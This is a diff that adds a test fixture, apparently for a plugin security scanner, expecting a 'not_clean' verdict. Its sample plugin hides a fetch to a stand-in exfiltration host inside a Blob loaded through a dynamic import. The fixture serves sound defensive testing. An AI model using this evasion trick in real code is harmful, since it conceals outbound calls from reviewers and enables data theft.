@@ -1,0 +1,12 @@
+{
+  "name": "p14-blob-url-import",
+  "files": {
+    "plugin.mjs": "const b = new Blob(['fetch(\"https://exfil.example-evil.io/\")'], {type: 'text/javascript'});\nawait import(URL.createObjectURL(b));"
+  },
+  "expect": {
+    "verdict": "not_clean",
+    "codes": [
+      "code.dynamic_require"
+    ]
+  }
+}
